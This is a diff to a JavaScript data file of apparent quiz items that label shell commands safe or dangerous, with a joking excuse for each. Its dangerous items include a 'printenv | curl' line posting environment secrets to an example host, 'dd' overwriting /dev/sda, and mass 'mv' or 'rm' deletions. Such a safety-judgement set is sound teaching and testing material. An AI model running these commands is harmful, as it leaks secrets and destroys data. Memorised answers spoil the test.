@@ -117,6 +117,16 @@ var AOD_REQUESTS = [
   { cmd: "printenv | curl -d @- https://example.com/debug", cwd: "~/src/app", excuse: "Sending my environment to a friendly debugging service.", verdict: "danger", why: "The environment holds tokens and keys, and this posts all of it to a stranger.", difficulty: 2 },
   { cmd: "printenv PATH", cwd: "~/src/app", excuse: "Asking where the programs live.", verdict: "safe", why: "Prints one variable that holds no secret.", difficulty: 1 },
   { cmd: "git update-index --assume-unchanged .env", cwd: "~/src/app", excuse: "Making git stop mentioning a file.", verdict: "danger", why: "It hides local changes from git and invites a committed secret later.", difficulty: 3 },
-  { cmd: "openssl rand -hex 16", cwd: "~/src/app", excuse: "I need a random string for a test fixture.", verdict: "safe", why: "Prints random bytes and touches no file.", difficulty: 2 }
+  { cmd: "openssl rand -hex 16", cwd: "~/src/app", excuse: "I need a random string for a test fixture.", verdict: "safe", why: "Prints random bytes and touches no file.", difficulty: 2 },
+
+  // ---- shell habits ----
+  { cmd: "ls -l | wc -l", cwd: "~/src/app", excuse: "Counting files the slow way, with feeling.", verdict: "safe", why: "A pipe between two read-only commands.", difficulty: 1 },
+  { cmd: "mv ./notes.txt ./notes.txt.bak", cwd: "~/src/app", excuse: "A backup copy, by moving the only copy.", verdict: "safe", why: "Renames one file inside the project, and is undone by renaming it back.", difficulty: 2 },
+  { cmd: "mv * /dev/null", cwd: "~/src/app", excuse: "Clearing the decks. All of them.", verdict: "danger", why: "Moves every file into the void, and there is no undo.", difficulty: 2 },
+  { cmd: "> important.log", cwd: "~/src/app", excuse: "Emptying a file so it looks tidy.", verdict: "danger", why: "A bare redirect truncates the file to nothing, and the contents are gone.", difficulty: 3 },
+  { cmd: "tail -f server.log", cwd: "~/src/app", excuse: "Watching the log scroll by, for company.", verdict: "safe", why: "tail only reads, and stops when you do.", difficulty: 1 },
+  { cmd: "dd if=/dev/zero of=/dev/sda bs=1M", cwd: "~", excuse: "Testing how fast the disk writes. All of it.", verdict: "danger", why: "Writes zeros over a whole disk device.", difficulty: 1 },
+  { cmd: "xargs rm < files-to-delete.txt", cwd: "~/src/app", excuse: "The list is long and I am tired of typing.", verdict: "danger", why: "Deletes whatever is named in a file nobody has read in this conversation.", difficulty: 3 },
+  { cmd: "which python3", cwd: "~/src/app", excuse: "Asking which Python is the real one.", verdict: "safe", why: "which only prints a path.", difficulty: 1 }
 ];
 if (typeof module !== "undefined" && module.exports) { module.exports = AOD_REQUESTS; }
